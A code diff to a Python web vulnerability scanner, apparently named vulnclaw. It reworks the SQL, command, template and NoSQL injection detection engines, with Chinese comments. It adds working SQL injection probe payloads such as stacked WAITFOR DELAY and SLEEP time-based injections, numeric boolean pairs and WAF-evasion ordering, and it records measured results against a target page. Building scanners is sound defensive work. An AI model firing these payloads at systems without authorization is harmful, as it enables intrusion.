@@ -19,6 +19,7 @@ from vulnclaw.core.utils import (
     build_attack_url, async_get, is_timeout_result,
 )
 from vulnclaw.engines.base import BaseEngine, _parse_response, is_server_output
+from vulnclaw.engines.base import classify_payload_family, WafBlockTracker
 from vulnclaw.core.stats import welch_significant, mean_of
 from typing import Dict, List, Optional, Tuple
 
@@ -107,6 +108,84 @@ def _converge_timeout(base_timeout, budget_left: float) -> float:
     return min(base, max(_BUDGET_MIN_TIMEOUT_S, left))
 
 
+# 2026-11-08（D1）：快失败探针选取 —— 独立成模块级纯函数，可被测试直接断言。
+# 缺陷原状：时间探针"找到第一条就 break" ⇒ 恒为 payloads 里第一条时间形态（MSSQL 的
+#   堆叠 WAITFOR）；MySQL/PostgreSQL 目标不认它，立刻返回 ⇒ 拿不到延时信号。布尔对
+#   "见到 1=2 就 break" ⇒ 而 payloads[:2] 本身就是 OR 真/假 对 ⇒ AND 族一条都收不进来；
+#   被 WAF 拦 " or " 的目标上 OR 族直接 403 ⇒ 快失败在任何布尔形态上都拿不到信号 ⇒
+#   下方 `if not _any_signal: return None` ⇒ 全量检测（含 A/B 复核）永不执行。
+# 实测 hard_lab /time_blind（只认 sleep/benchmark）：旧探针集 0/4 命中（0.47~0.51s），
+#   把 `1 AND SLEEP(5)` 挪进探针集后 2/2 命中（8.49s / 8.52s）——判据 `_probe_elapsed >= 1.5`
+#   无罪，坏的是"发给目标的是哪一种方言"。
+_TIME_PROBE_KEYS = ('SLEEP(', 'PG_SLEEP(', 'WAITFOR DELAY', 'DBMS_LOCK.SLEEP')
+# 已识别数据库 → 优先方言。字典里没有的库（含 'All'）走双向兜底。
+_DB_TIME_PREF = {
+    'MySQL': ('SLEEP(',),
+    'PostgreSQL': ('PG_SLEEP(',),
+    'Oracle': ('DBMS_LOCK.SLEEP',),
+    'SQL Server': ('WAITFOR DELAY',),
+}
+_FALLBACK_TIME_PREF = ('SLEEP(', 'WAITFOR DELAY')
+# 布尔族：OR / AND 各保真、假一对。OR 族优先（payloads[:2] 已含），
+# AND 族补齐 —— 拦 " or " 的 WAF 上 OR 族必 403，只有 AND 能落地。
+_BOOL_PAIRS = (
+    (' OR 1=1', ' OR 1=2'),
+    ('AND 1=1', 'AND 1=2'),
+    ('AND 1=2', 'AND 1=1'),
+    ('1=1', '1=2'),
+)
+# 探针总数上限：快失败是"要不要进全量"的优化，本身不能变成一次全量扫描。
+_FAST_FAIL_MAX_PROBES = 6
+
+
+def select_fast_fail_probes(
+    payloads: List[Tuple[str, str]],
+    db_type: str = 'All',
+    limit: int = _FAST_FAIL_MAX_PROBES,
+) -> List[Tuple[str, str]]:
+    """按方言优先级挑选快失败探针（纯函数，无 IO，可单测）。
+
+    顺序：payloads 前两条（通常是 OR 布尔对）→ 本库方言的延时探针最多 2 条
+    （排除 `SLEEP(0)` / `0:0:0` 这类对照形态：白花一次请求拿不到延时信号）
+    → OR / AND 各保真、假一对。去重后截断到 `limit`。
+    """
+    payloads = list(payloads or [])
+    probes: List[Tuple[str, str]] = list(payloads[:2])
+
+    pref = _DB_TIME_PREF.get(db_type) or _FALLBACK_TIME_PREF
+    time_probes: List[Tuple[str, str]] = []
+    for _p, _d in payloads:
+        _up = str(_p).upper()
+        if not any(k in _up for k in _TIME_PROBE_KEYS):
+            continue
+        if 'SLEEP(0)' in _up or '0:0:0' in str(_p):
+            continue
+        if (_p, _d) not in time_probes:
+            time_probes.append((_p, _d))
+    # 稳定排序：本库方言在前，其余按原始顺序兜底（不认方言的目标也不能一条都不发）
+    time_probes.sort(
+        key=lambda pd: 0 if any(k in str(pd[0]).upper() for k in pref) else 1
+    )
+    for tp in time_probes[:2]:
+        if tp not in probes:
+            probes.append(tp)
+
+    for true_mark, false_mark in _BOOL_PAIRS:
+        t = f = None
+        for _p, _d in payloads:
+            _up = str(_p).upper()
+            if t is None and true_mark in _up:
+                t = (_p, _d)
+            if f is None and false_mark in _up:
+                f = (_p, _d)
+            if t is not None and f is not None:
+                break
+        for cand in (t, f):
+            if cand and cand not in probes:
+                probes.append(cand)
+
+    return probes[:max(1, int(limit or _FAST_FAIL_MAX_PROBES))]
+
 # ============================================================
 # SQLiEngine（修复：指纹缓存 + 时间盲注基线）
 # ============================================================
@@ -173,25 +252,48 @@ class SQLiEngine(BaseEngine):
     }
 
     COMMON_PAYLOADS = [
-        # 无特征布尔对（WAF 绕过，线2.1）：不含 union/--/*/#/' or '，置于头部以命中 payload 截断
+        # ========================================================
+        # 2026-11-08 修（数值型注入漏报）—— 顺序即优先级：
+        # `_get_payloads_for_db` 末尾是 `unique[:max_count]`，而
+        # `self.max_payloads = 20` ⇒ **列表尾部会被直接截掉**，
+        # 于是"放进去"≠"会被发出去"。所以数值型形态必须占头部。
+        # ========================================================
+        # 原表全是"引号闭合型"（1' AND 1=1 / 1'1 …）。对**数值型**参数
+        # （?id=1 直接拼进 SQL）引号会让语句报错、响应被吞成空 body
+        # （实测 /ReadNews.aspx?id=1 返回 200 但 len=0）⇒ 无差分无回显，
+        # 布尔判据全部落空。
+        # ⚠️ 另一处坑：`build_attack_url` 是**替换**参数值而不是追加，
+        # 所以 payload 必须自带前导数字（`1 OR 1=1`），
+        # 写成 `OR 1=1` 会被拼成 `id=OR+1%3D1` → 参数失效 → len=0。
+        # 实测（id=1 基线 13528B / id=2 基线 30614B）：
+        #   id=1 OR 1=1   → 22936   id=1 OR 1=2  → 13528   ← 差分成立
+        #   id=2 AND 1=1  → 30644   id=2 AND 1=2 → 13534   ← 差分成立
+        #   id=1 AND 1=1  → 13534   （与基线同长，此对在本目标无差分）
+        ("1 OR 1=1", "数值布尔真(OR,基线上)"),
+        ("1 OR 1=2", "数值布尔假(OR,基线上)"),
+        ("2 AND 1=1", "数值布尔真(AND,基线上)"),
+        ("2 AND 1=2", "数值布尔假(AND,基线上)"),
+        ("1 AND 1=1", "数值布尔真(AND,基线下)"),
+        ("1 AND 1=2", "数值布尔假(AND,基线下)"),
+        # 数值参数的堆叠时间注入：引号形态 `1' WAITFOR DELAY '0:0:5'--`
+        # 在数值参数上直接报错（body 为空），分号堆叠形态实测 +5.3s 稳定复现
+        # （5495~5651ms vs 对照 865ms）。
+        ("1;WAITFOR DELAY '0:0:5'--", "MSSQL堆叠时间(数值参数)"),
+        ("1;WAITFOR DELAY '0:0:0'--", "MSSQL堆叠时间对照"),
+        ("1 AND SLEEP(5)", "MySQL时间盲注(数值参数)"),
+        ("1 AND SLEEP(0)", "MySQL时间盲注对照(数值参数)"),
+        # ---- 以下为引号闭合型（字符串型参数用），保持在 20 条截断线内 ----
+        # 无特征布尔对（WAF 绕过，线2.1）：不含 union/--/*/#/' or '
         ("1'1", "数字自逆布尔"),
         ("1'2", "数字自逆布尔对比"),
         ("1'OR 1=1", "无空格OR布尔"),
         ("1'OR 1=2", "无空格OR布尔对比"),
-        ("1=1", "裸数字布尔"),
-        ("1=2", "裸数字布尔对比"),
         ("1' AND SLEEP(5)", "时间盲注-无注释"),
         ("' OR '1'='1", "经典布尔绕过"),
-        ("' OR 1=1#", "MySQL注释绕过"),
-        ("' OR 1=1-- -", "PostgreSQL注释"),
-        ("' OR 1=1/*", "Oracle注释"),
         ("1' AND '1'='1", "闭合绕过"),
         ("1' AND '1'='2", "布尔对比"),
-        ("1' AND 1=1#", "数字布尔"),
-        ("1' AND 1=2#", "数字布尔对比"),
         ("'", "单引号探测"),
         ('"', "双引号探测"),
-        ("1'", "数字+单引号"),
     ]
 
     MYSQL_PAYLOADS = [
@@ -448,6 +550,57 @@ class SQLiEngine(BaseEngine):
             return False
         return re.sub(r'\d+', '#', ta) == re.sub(r'\d+', '#', tb)
 
+    def _boolean_reverse_baseline_signature(
+        self,
+        normal_resp: Tuple[int, str, Dict],
+        attack_text: str,
+        reverse_text: str,
+        payload: str,
+        reverse_payload: str,
+    ) -> Tuple[bool, str, float, float]:
+        """布尔盲注的**语义签名**：真命题偏离基线，逆命题回到基线。
+
+        2026-11-08 新增（ReadNews.aspx?id= 漏报的最后一环）。此前唯一能"确认"
+        布尔盲注的路径是 `_digits_only_diff`（要求两侧去数字后骨架完全一致），
+        它只覆盖"2 rows vs 0 rows"这类**同构**响应。真实靶场里更常见的是
+        **行数不同导致整段 HTML 长度级差异**（实测 `1 OR 1=1` 22936B vs
+        `1 OR 1=2` 13528B），骨架必然不同 ⇒ 该判据失效 ⇒ 落到反射验证 ⇒
+        盲注本来就没有回显 ⇒ 一律降级"疑似"。**判据缺一条，真洞只能报 Medium 疑似。**
+
+        本判据不是放宽，而是补上语义约束（三条同时成立，任一不满足即不确认）：
+        ① 攻击侧显著偏离基线（>=30%）；
+        ② 逆命题**回到基线**（<=15%）——这一条是反射/SPA 噪声判不了假的：
+           回显型目标的差异随输入线性变化，逆命题不会恰好回到基线；
+        ③ 两侧差值的**落差**（attack_diff - reverse_diff >= 20 个百分点），
+           排除"两侧都偏离基线但幅度不同"的抖动形态。
+
+        返回 (是否成立, 说明, attack_diff, reverse_diff)。
+        """
+        try:
+            a_diff = 0.0
+            r_diff = 0.0
+            _a_has, a_diff = self.has_response_diff(
+                normal_resp,
+                (200, self.strip_payload_reflection(attack_text or "", payload), {}),
+                threshold=0.15,
+            )
+            _r_has, r_diff = self.has_response_diff(
+                normal_resp,
+                (200, self.strip_payload_reflection(reverse_text or "", reverse_payload), {}),
+                threshold=0.15,
+            )
+        except Exception as e:  # noqa: BLE001
+            logger.debug(f"布尔签名判定异常（按不成立处理）: {e}")
+            return False, "signature_error", 0.0, 0.0
+
+        if a_diff < 0.30:
+            return False, f"攻击侧偏离不足({a_diff:.1%}<30%)", a_diff, r_diff
+        if r_diff > 0.15:
+            return False, f"逆命题未回基线({r_diff:.1%}>15%)", a_diff, r_diff
+        if (a_diff - r_diff) < 0.20:
+            return False, f"两侧落差不足({a_diff - r_diff:.1%}<20pp)", a_diff, r_diff
+        return True, f"真命题偏离 {a_diff:.1%} / 逆命题回基线 {r_diff:.1%}", a_diff, r_diff
+
     def _generate_reverse_payload(self, payload: str) -> Optional[str]:
         for pattern, replacement in [
             # 线2.1 WAF 绕过无特征布尔对：精确逆。
@@ -693,19 +846,9 @@ class SQLiEngine(BaseEngine):
             and _budget_left() >= _BUDGET_RESERVE_S
         )
         if _run_fast_fail:
-            probes = list(payloads[:2])
-            for _p, _d in payloads:
-                _up = str(_p).upper()
-                if any(k in _up for k in ('SLEEP(', 'PG_SLEEP(', 'WAITFOR DELAY', 'DBMS_LOCK.SLEEP')):
-                    if (_p, _d) not in probes:
-                        probes.append((_p, _d))
-                    break
-            for _p, _d in payloads:
-                if '1=1' in str(_p) or '1=2' in str(_p) or 'AND 1' in str(_p).upper():
-                    if (_p, _d) not in probes:
-                        probes.append((_p, _d))
-                    break
-
+            # 2026-11-08 修（D1）：探针选取抽到模块级 select_fast_fail_probes()，
+            # 缺陷与实测数据见该函数上方注释；此处只保留调用点。
+            probes = select_fast_fail_probes(payloads, db_type)
             _any_signal = False
             _probe_budget_out = False
             for _probe_payload, _probe_desc in probes:
@@ -784,7 +927,15 @@ class SQLiEngine(BaseEngine):
         # （预算耗尽时不再整份丢弃 —— 这正是本次修复的核心收益）。
         _confirmed: Optional[Dict] = None
 
-        for payload, desc in payloads:
+        # 2026-11-09：WAF 阻断按 payload 族跟踪（同族被拦只放弃该族），
+        # 避免"只拦 OR 族"的 WAF 顺手丢掉 AND/quote/time 族的真洞。
+        _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
+        _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
+
+        for _idx, (payload, desc) in enumerate(payloads):
+            _fam = _payload_families[_idx]
+            if _waf_tracker.exhausted(_fam):
+                continue
             # 2026-10-20：分阶段收口的**主收益点**。_get_payloads_for_db 把 param 相关
             # payload 前置，且布尔/报错类天然排在时间盲注类之前 ⇒ 预算耗尽时 break，
             # 前面已判定的 finding 会正常 return，不被外层 wait_for 整轮砍掉。
@@ -857,7 +1008,7 @@ class SQLiEngine(BaseEngine):
                         self.log_debug(f"攻击响应不稳定 (状态码 {attack_status})，跳过 payload: {payload[:30]}")
                         # P1-15b：目标持续不可达/限流（含反制封禁判定为 status 0）
                         # → 继续全量检测只会空转放大请求量，达到阈值即停。
-                        if self._note_waf_block(url, param) >= _UNSTABLE_BAIL:
+                        if self._note_unstable_block(url, param) >= _UNSTABLE_BAIL:
                             self.log_debug("目标持续不稳定，停止该参数后续 SQLi 检测")
                             break
                         continue
@@ -871,9 +1022,12 @@ class SQLiEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    # P1-15b：绕过未成功且已被拦 ≥2 次 → 停止该参数后续检测
-                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
-                        self.log_debug("WAF 持续阻断且绕过未成功，停止该参数后续 SQLi 检测")
+                    # 2026-11-09：族级 bail —— 同族被拦达阈值只放弃该族；多族被拦才放弃参数。
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
 
@@ -887,8 +1041,11 @@ class SQLiEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
-                        self.log_debug(f"WAF ({waf_type}) 持续阻断且绕过未成功，停止后续检测")
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
 
@@ -1022,23 +1179,37 @@ class SQLiEngine(BaseEngine):
                             # 回显”误判为 SQL 布尔盲注。若无害对照值也产生同量级响应差异，
                             # 说明差异与 SQL 语义无关（仅参数值被回显），按 fail-closed 不报；
                             # 真注入仍由 error-based / time-based 及声明侧 sql_error 覆盖。
+                            # 2026-11-08 修（数值参数漏报本族首因）：良性对照必须**本身有效**。
+                            # 实测 ReadNews.aspx?id=1：`?id=1zq7benign`（非数值打进数值参数）
+                            # 让后端 SQL 报错被吞 ⇒ 响应体长 0 ⇒ 与基线 diff≈0.83 ⇒ 本段
+                            # 判「良性值也产生差异 ⇒ 纯回显噪声」⇒ return None，把**A/B 已
+                            # 通过**的真布尔盲注当场否决。即：破掉的对照被当成了证据。
+                            # 现改为：对照响应为 0/429/5xx/空体 ⇒ 该对照无效，不得据此否决。
                             _benign = '1zq7benign'
                             try:
                                 _bu = build_attack_url(url, param, _benign, parsed_query)
                                 _br = await async_get(_bu, session=session, timeout=timeout, no_retry=True)
-                                if isinstance(_br, tuple) and len(_br) >= 2 \
-                                        and _br[0] not in (0, 429) and _br[0] < 500:
-                                    _bhas, _bdiff = self.has_response_diff(
-                                        normal_resp,
-                                        (_br[0], self.strip_payload_reflection(_br[1] or "", _benign), {}),
-                                        threshold=0.15,
-                                    )
-                                    if _bhas and _bdiff >= 0.15:
+                                if isinstance(_br, tuple) and len(_br) >= 2:
+                                    _b_status, _b_text = _br[0], (_br[1] or "")
+                                    if _b_status in (0, 429) or _b_status >= 500 \
+                                            or not _b_text.strip():
                                         self.log_debug(
-                                            f"参数 {param} 良性对照亦产生响应差异，"
-                                            f"判定纯回显噪声，按 fail-closed 不报布尔盲注"
+                                            f"参数 {param} 良性对照响应无效（HTTP {_b_status}，"
+                                            f"体长 {len(_b_text)}）⇒ 该对照不构成证据，"
+                                            f"不据此否决 A/B 已通过的布尔差异"
                                         )
-                                        return None
+                                    else:
+                                        _bhas, _bdiff = self.has_response_diff(
+                                            normal_resp,
+                                            (_b_status, self.strip_payload_reflection(_b_text, _benign), {}),
+                                            threshold=0.15,
+                                        )
+                                        if _bhas and _bdiff >= 0.15:
+                                            self.log_debug(
+                                                f"参数 {param} 良性对照亦产生响应差异，"
+                                                f"判定纯回显噪声，按 fail-closed 不报布尔盲注"
+                                            )
+                                            return None
                             except Exception:  # noqa: BLE001
                                 logger.debug("suppressed exception (engine audit)")
                             # ⑧ 第二层补充：A/B逆命题通过后，重放攻击请求做稳定性复核，
@@ -1089,6 +1260,50 @@ class SQLiEngine(BaseEngine):
                                     'digit_skeleton_verified': True,
                                 }
                                 break
+                            # 2026-11-08 新增（见 _boolean_reverse_baseline_signature 文档串）：
+                            # 数值布尔盲注的真实形态常是「真命题整段变长 / 逆命题回到基线」
+                            # （实测 22936B vs 13528B vs 基线 13255B），数字骨架判据必然失效、
+                            # 盲注又无回显 ⇒ 只能报 Medium 疑似。此处补上语义判据后即可确认。
+                            _rev_text = ''
+                            if reverse_payload and _budget_left() >= _BUDGET_RESERVE_S:
+                                try:
+                                    _rvu = build_attack_url(url, param, reverse_payload, parsed_query)
+                                    _rv = await async_get(_rvu, session=session, timeout=timeout, no_retry=True)
+                                    if (isinstance(_rv, tuple) and len(_rv) >= 2
+                                            and _rv[0] not in (0, 429) and _rv[0] < 500):
+                                        _rev_text = _rv[1] or ''
+                                except Exception:  # noqa: BLE001
+                                    _rev_text = ''
+                            if _rev_text:
+                                _sig_ok, _sig_why, _a_d, _r_d = self._boolean_reverse_baseline_signature(
+                                    normal_resp, attack_text, _rev_text, payload, reverse_payload
+                                )
+                                if _sig_ok:
+                                    self.log_debug(
+                                        f'参数 {param} 布尔语义签名成立：{_sig_why}'
+                                    )
+                                    _confirmed = {
+                                        'url': url,
+                                        'parameter': param,
+                                        'payload': payload,
+                                        'type': f'SQL注入-布尔盲注({desc})',
+                                        'severity': 'High' if _a_d > 0.5 else 'Medium',
+                                        'engine_confidence': '高' if _a_d > 0.5 else '中',
+                                        'confidence': 'high' if _a_d > 0.5 else 'medium',
+                                        'evidence': f'{_sig_why}（逆命题 {reverse_payload}）',
+                                        'diff_ratio': _a_d,
+                                        'reverse_diff_ratio': _r_d,
+                                        'elapsed': elapsed,
+                                        'db_type': db_type,
+                                        'method': 'boolean_based',
+                                        'ab_verified': True,
+                                        'reverse_baseline_verified': True,
+                                        'reflection_verified': False,
+                                    }
+                                    break
+                                self.log_debug(
+                                    f'参数 {param} 布尔语义签名不成立：{_sig_why}'
+                                )
                             # ⑥ 反射证据验证：注入唯一12位token，剥离基线后确认反射，
                             #    有反射才可报 High；无反射一律降级（抗SPA噪声/参数化误报）
                             if _budget_left() <= 0:
@@ -1160,7 +1375,12 @@ class SQLiEngine(BaseEngine):
                                 timeout=_converge_timeout(settings.timeout, _budget_left()),
                                 no_retry=True
                             )
-                            if isinstance(bresp, tuple) and len(bresp) >= 2:
+                            # 2026-11-08：无效对照（0/429/5xx/空体）不构成证据，见上方同名注释。
+                            # 否则「非数值打进数值参数 ⇒ 后端报错被吞 ⇒ 空响应」会把
+                            # benign_diff 撑到 0.8+，反向否决真实差异。
+                            if isinstance(bresp, tuple) and len(bresp) >= 2 \
+                                    and bresp[0] not in (0, 429) and bresp[0] < 500 \
+                                    and (bresp[1] or "").strip():
                                 _, benign_diff = self.has_response_diff(
                                     normal_resp,
                                     (bresp[0], self.strip_payload_reflection(bresp[1] or "", benign_probe), {}),
@@ -1433,7 +1653,15 @@ class CMDIEngine(BaseEngine):
         # 2026-10-21：已确认的 finding 存局部变量，break 后统一 return。
         _confirmed: Optional[Dict] = None
 
-        for payload, desc in payloads:
+        # 2026-11-09：WAF 阻断按 payload 族跟踪（同族被拦只放弃该族），
+        # 避免"只拦 OR 族"的 WAF 顺手丢掉 AND/quote/time 族的真洞。
+        _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
+        _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
+
+        for _idx, (payload, desc) in enumerate(payloads):
+            _fam = _payload_families[_idx]
+            if _waf_tracker.exhausted(_fam):
+                continue
             # 2026-10-21：主循环预算门 —— 预算耗尽 break，已确认结果照样带回。
             if _budget_left() <= 0:
                 self.log_debug(f"主 payload 循环预算耗尽（{param}），提前收口并返回已确认结果")
@@ -1471,23 +1699,39 @@ class CMDIEngine(BaseEngine):
 
                 # 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— async_get 超时是**返回 status=0** 而非抛异常 ⇒ 原 `except asyncio.TimeoutError` 恒不可达；「状态码 0 就跳过」会把时间盲注的最强信号（请求被 SLEEP 挂住）当成"响应不稳定"丢弃 ⇒ 目标挂死时时间盲注类**命令注入**静默漏检。故必须在跳过之前显式判定。
                 if is_timeout_result(attack_resp):
+                    # 2026-11-08：**原实现直接产出 finding**（`命令注入-时间盲注疑似`，Medium），
+                    # evidence 里自己写着「未通过 A/B 复核」—— 这是把未验证的观测当证据入库，
+                    # 且 `break` 让下面 1706 行的 A/B 复核根本没机会跑。真实扫描里目标一旦慢/
+                    # 被防火墙静默丢包，任何 `;sleep 5` payload 都会超时 ⇒ 100% 恒真误报。
+                    # 现在：超时只是**线索**，必须走同一套 A/B 复核（延时 payload 两次都慢 +
+                    # sleep 0 对照明显更快）才认；复核不通过一律不报（fail-closed）。
                     if is_time_based and not _timeout_truncated:
-                        _confirmed = {
-                            'url': url,
-                            'parameter': param,
-                            'payload': payload,
-                            'type': f'命令注入-时间盲注疑似({desc})',
-                            'severity': 'Medium',
-                            'engine_confidence': '中',
-                            'confidence': 'medium',
-                            'evidence': (
-                                f"请求超时 ({req_timeout}s)，可能触发 sleep 也可能为网络慢，"
-                                f"未通过 A/B 复核"
-                            ),
-                            'time_based': True,
-                            'timeout': True
-                        }
-                        break
+                        _v_ok, _v_slow, _v_fast = await self._verify_time_based_cmdi(
+                            payload, url, param, parsed_query, session, compliant,
+                            deadline=_deadline,
+                        )
+                        if _v_ok:
+                            _confirmed = {
+                                'url': url,
+                                'parameter': param,
+                                'payload': payload,
+                                'type': f'命令注入-时间盲注({desc})',
+                                'severity': 'High',
+                                'engine_confidence': '高',
+                                'confidence': 'high',
+                                'evidence': (
+                                    f"请求超时后 A/B 复核通过：延时 payload 两次平均 "
+                                    f"{sum(_v_slow)/2:.1f}s，sleep 0 对照 {_v_fast:.1f}s"
+                                ),
+                                'time_based': True,
+                                'timeout': True,
+                                'time_verified': True,
+                            }
+                            break
+                        self.log_debug(
+                            f"请求超时但 A/B 复核未通过（延时 {_v_slow} / 对照 {_v_fast:.1f}s），"
+                            f"按网络慢处理，不判时间盲注")
+                        continue
                     if is_time_based and _timeout_truncated:
                         self.log_debug(
                             f"请求超时但超时被预算截断（{req_timeout}s < {_base_timeout}s），"
@@ -1517,9 +1761,12 @@ class CMDIEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    # P1-15b：绕过未成功且已被拦 ≥2 次 → 停止该参数后续检测
-                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
-                        self.log_debug("WAF 持续阻断且绕过未成功，停止该参数后续检测")
+                    # 2026-11-09：族级 bail —— 同族被拦达阈值只放弃该族；多族被拦才放弃参数。
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
 
@@ -1533,8 +1780,11 @@ class CMDIEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
-                        self.log_debug(f"WAF ({waf_type}) 持续阻断且绕过未成功，停止后续检测")
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
 
@@ -2215,17 +2465,37 @@ class SSTIEngine(BaseEngine):
                             'template_engine': engine,
                         }
                     elif not is_in_normal_response and len(text) < 500:
+                        # 2026-11-08：此处原先直接写 `context_verified: True` —— 但这条分支
+                        # 恰恰是「**模板上下文没有验证通过**」才走到的（上面的 if 已排除）。
+                        # 把未做的事标成已验证，就是伪造自证：下游网关按该标记放行，
+                        # 人工看一眼才发现「49」只是个巧合。
+                        # 现在：老实标 context_verified=False，并且**必须**补一次不同算式的
+                        # 二次复核（_verify_calc：{{1337*2}}→2674）。复核通过才是 medium/high，
+                        # 复核不过只给 Low + needs_manual —— 单次「响应里有 49」在真实站点上
+                        # 完全可能来自价格、计数、分页等无关数字。
+                        calc_verified = await self._verify_calc(
+                            payload, url, param, parsed_query, session, compliant,
+                            _deadline=_deadline,
+                        )
+                        _ev = f"响应中出现 '{expected}'（{payload} 的算术结果），原响应不包含此值"
+                        if calc_verified:
+                            _ev += "；二次复核 {{1337*2}}→2674 同样命中，排除数字巧合"
+                        else:
+                            _ev += "；二次复核未命中，可能只是页面上的无关数字，需人工确认"
                         return {
                             'url': url,
                             'parameter': param,
                             'payload': payload,
                             'type': f'SSTI-L1算术检测({engine})',
-                            'engine_confidence': '中',
-                            'confidence': 'medium',
-                            'evidence': f"响应中出现 '{expected}'，原响应不包含此值",
+                            'severity': 'Medium' if calc_verified else 'Low',
+                            'engine_confidence': '高' if calc_verified else '低',
+                            'confidence': 'high' if calc_verified else 'low',
+                            'evidence': _ev,
                             'diff_ratio': 0.5,
                             'engine': engine,
-                            'context_verified': True
+                            'calc_verified': calc_verified,
+                            'context_verified': False,
+                            'needs_manual': not calc_verified,
                         }
                     else:
                         logger.debug(f"⏭️ SSTI L1 疑似误报: {expected} 在原始响应中已存在或出现在HTML属性中")
@@ -2593,7 +2863,15 @@ class NoSQLEngine(BaseEngine):
         # 2026-10-21：已确认的 finding 存局部变量，break 后统一 return。
         _confirmed: Optional[Dict] = None
 
-        for payload, desc in payloads:
+        # 2026-11-09：WAF 阻断按 payload 族跟踪（同族被拦只放弃该族），
+        # 避免"只拦 OR 族"的 WAF 顺手丢掉 AND/quote/time 族的真洞。
+        _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
+        _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
+
+        for _idx, (payload, desc) in enumerate(payloads):
+            _fam = _payload_families[_idx]
+            if _waf_tracker.exhausted(_fam):
+                continue
             # 2026-10-21：主循环预算门 —— 预算耗尽 break，已确认结果照样带回。
             if _budget_left() <= 0:
                 self.log_debug(f"主 payload 循环预算耗尽（{param}），提前收口并返回已确认结果")
@@ -2637,9 +2915,12 @@ class NoSQLEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    # P1-15b：绕过未成功且已被拦 ≥2 次 → 停止该参数后续检测
-                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
-                        self.log_debug("WAF 持续阻断且绕过未成功，停止该参数后续检测")
+                    # 2026-11-09：族级 bail —— 同族被拦达阈值只放弃该族；多族被拦才放弃参数。
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
 
@@ -2653,8 +2934,11 @@ class NoSQLEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
-                        self.log_debug(f"WAF ({waf_type}) 持续阻断且绕过未成功，停止后续检测")
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
 
@@ -2784,7 +3068,7 @@ class NoSQLEngine(BaseEngine):
                     return None
                 try:
                     obj = _json.loads(s)
-                except Exception:  # noqa: BLE001
+                except Exception:  # noqa: BLE001 - 注入探测容错：单请求异常跳过该 payload，继续下一族
                     return None
 
                 def _walk(o, out, depth=0):
@@ -2944,7 +3228,7 @@ class RFIEngine(BaseEngine):
                         }
             except asyncio.CancelledError:
                 raise
-            except Exception as e:  # noqa: BLE001
+            except Exception as e:  # noqa: BLE001 - 注入探测容错：单请求异常跳过该 payload，继续下一族
                 self.log_debug(f"RFI 检测异常 {param}: {e}")
 
         return None
